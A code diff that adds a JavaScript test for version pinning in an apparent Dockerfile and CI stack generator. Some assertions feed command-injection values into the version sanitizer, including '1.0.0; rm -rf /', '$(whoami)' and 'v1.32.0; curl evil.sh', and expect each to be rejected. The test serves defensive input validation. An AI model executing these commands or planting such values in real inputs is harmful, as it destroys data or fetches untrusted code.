@@ -16,12 +16,14 @@ import {
   generateStackBlueprint,
   generateStackBundleFiles,
   generateTerraformStack,
+  getActiveVersionPins,
   normalizeConfig,
   parseStackSpec,
   resolveComponents,
   resolveImageReference,
   sanitizeAptPackages,
-  sanitizeTag
+  sanitizeTag,
+  sanitizeVersionPin
 } from './generator.js';
 import { highlightCode } from './highlight.js';
 import { generateArchitectureSvg, generateReferenceArchitectureSvg } from './diagram.js';
@@ -909,4 +911,98 @@ test('styles.css mobile media queries prevent squeezed code panels and horizonta
   assert.match(block1024, /\.tab-panel\.tab-panel-fill\s*>\s*\.code-block\s*\{[^}]*min-height:\s*\d+px;/, 'Mobile fill code-block must have explicit min-height');
   assert.match(block680, /overflow-x:\s*clip;/, 'Small mobile viewport should clip stray horizontal overflow');
   assert.match(block680, /\.topbar\s*\{[^}]*position:\s*static;/, 'Small mobile topbar should unstick to preserve vertical space');
+});
+
+test('expanded version pinning supports 20+ components, custom overrides, sanitization, and stack-spec round-trip', () => {
+  // Verify expanded catalog versionPin coverage
+  const pinnableIds = Object.values(catalog.COMPONENTS)
+    .filter((c) => Boolean(c.versionPin))
+    .map((c) => c.id);
+  assert.ok(pinnableIds.length >= 20, `Expected at least 20 pinnable components, got ${pinnableIds.length}`);
+  for (const id of ['aws-cli', 'terraform', 'helm', 'kustomize', 'kubelogin', 'argocd', 'flux', 'powershell', 'jq-yq', 'trivy', 'tflint', 'golang']) {
+    assert.ok(pinnableIds.includes(id), `Expected ${id} to support version pinning`);
+  }
+
+  // Verify sanitizeVersionPin accepts valid versions and rejects injection payloads
+  assert.deepEqual(sanitizeVersionPin('v1.32.4'), { valid: true, value: 'v1.32.4' });
+  assert.deepEqual(sanitizeVersionPin('2.24.0+build.1'), { valid: true, value: '2.24.0+build.1' });
+  assert.deepEqual(sanitizeVersionPin('1.0.0; rm -rf /'), { valid: false, value: '' });
+  assert.deepEqual(sanitizeVersionPin('$(whoami)'), { valid: false, value: '' });
+
+  // Custom overrides flow into getActiveVersionPins, Dockerfile, and stack-spec.json
+  const customCfg = {
+    runner: 'github-runner',
+    imageSource: 'custom',
+    components: ['kubectl', 'helm', 'terraform', 'trivy', 'python'],
+    pinVersions: true,
+    versionOverrides: {
+      GITHUB_RUNNER_VERSION: '2.323.0',
+      KUBECTL_VERSION: 'v1.32.1',
+      HELM_VERSION: 'v3.16.4',
+      TERRAFORM_VERSION: '1.10.5'
+    }
+  };
+  const active = getActiveVersionPins(customCfg);
+  assert.equal(active.applicable, true);
+  assert.equal(active.pins.length, 5); // runner + kubectl + helm + terraform + trivy
+  assert.equal(active.unpinnedComponents.length, 1); // python
+  assert.equal(active.unpinnedComponents[0].id, 'python');
+  assert.equal(active.pins.find((p) => p.arg === 'KUBECTL_VERSION').value, 'v1.32.1');
+  assert.equal(active.pins.find((p) => p.arg === 'KUBECTL_VERSION').isCustom, true);
+  assert.equal(active.pins.find((p) => p.arg === 'TRIVY_VERSION').isCustom, false);
+
+  const df = generateDockerfile(customCfg);
+  assert.match(df, /^ARG GITHUB_RUNNER_VERSION=2\.323\.0$/m);
+  assert.match(df, /^ARG KUBECTL_VERSION=v1\.32\.1$/m);
+  assert.match(df, /^ARG HELM_VERSION=v3\.16\.4$/m);
+  assert.match(df, /^ARG TERRAFORM_VERSION=1\.10\.5$/m);
+  assert.match(df, /^ARG TRIVY_VERSION=/m);
+
+  // Blueprint includes pinnedVersions and parseStackSpec round-trips custom overrides
+  const bp = generateStackBlueprint(customCfg);
+  assert.equal(bp.spec.image.pinnedVersions.KUBECTL_VERSION, 'v1.32.1');
+  assert.equal(bp.spec.image.pinnedVersions.HELM_VERSION, 'v3.16.4');
+  const roundTripped = parseStackSpec(bp.json);
+  assert.equal(roundTripped.pinVersions, true);
+  assert.equal(roundTripped.versionOverrides.KUBECTL_VERSION, 'v1.32.1');
+  assert.equal(roundTripped.versionOverrides.HELM_VERSION, 'v3.16.4');
+
+  // Prebuilt fok666 with no extra tools is not applicable for pinning
+  const prebuiltPins = getActiveVersionPins({
+    runner: 'github-runner',
+    imageSource: 'fok666',
+    fok666Profile: 'iac',
+    components: catalog.PRESETS.iac.components,
+    pinVersions: true
+  });
+  assert.equal(prebuiltPins.applicable, false);
+  assert.equal(prebuiltPins.pins.length, 0);
+
+  // Thin-extension fok666 pins only the extra layered components and triggers SEC-004 when unpinned
+  const extCfg = {
+    runner: 'github-runner',
+    imageSource: 'fok666',
+    fok666Profile: 'minimal',
+    components: ['kubectl', 'trivy'],
+    pinVersions: false
+  };
+  const extPins = getActiveVersionPins(extCfg);
+  assert.equal(extPins.applicable, true);
+  assert.deepEqual(extPins.pins.map((p) => p.arg), ['KUBECTL_VERSION', 'TRIVY_VERSION']);
+  const extReport = validateConfig(extCfg);
+  assert.ok(extReport.findings.some((f) => f.id === 'SEC-004'), 'Thin extension with unpinned tools should emit SEC-004');
+
+  // Invalid custom version override emits INPUT-002 error
+  const badPinReport = validateConfig({
+    ...customCfg,
+    versionOverrides: { KUBECTL_VERSION: 'v1.32.0; curl evil.sh' }
+  });
+  assert.ok(badPinReport.findings.some((f) => f.id === 'INPUT-002' && f.severity === 'error'));
+
+  // index.html includes the expandable version pins editor panel
+  const html = fs.readFileSync(new URL('../index.html', import.meta.url), 'utf8');
+  assert.match(html, /id="version-pins-panel"/);
+  assert.match(html, /id="version-pins-grid"/);
+  assert.match(html, /id="copy-build-args-btn"/);
+  assert.match(html, /id="reset-version-pins-btn"/);
 });
